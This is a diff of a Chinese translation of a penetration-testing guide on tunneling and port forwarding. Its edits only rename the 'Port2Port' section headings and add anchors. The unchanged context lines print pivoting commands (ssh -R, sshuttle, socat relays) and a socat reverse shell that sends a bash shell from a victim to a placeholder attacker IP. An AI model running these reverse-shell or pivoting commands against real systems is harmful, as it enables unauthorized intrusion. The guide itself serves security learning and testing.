@@ -43,7 +43,7 @@ SSH 图形连接（X）
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>远程端口到端口转发
+### <span class="translation-source-anchor" id="remote-port2port"></span>远程 Port2Port 转发
 
 在 SSH 服务器上打开新端口 --> 其他端口
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### 端口到端口转发
+### <span class="translation-source-anchor" id="port2port"></span>Port2Port 转发
 
 本地端口 --> 受控主机（SSH）--> 第三台主机:端口
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 Metasploit 的 `portfwd` 支持本地和远程转发，而其 SOCKS 代理模块旨在与会话路由或 `autoroute` 配合使用；在这些示例中，默认监听端口为 1080。<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### <span class="translation-source-anchor" id="port2port-1"></span>端口到端口
+### <span class="translation-source-anchor" id="port2port-1"></span>Port2Port 转发
 
 本地端口 --> 已攻陷主机（活动会话）--> 第三台主机:端口
 
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port 转发
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
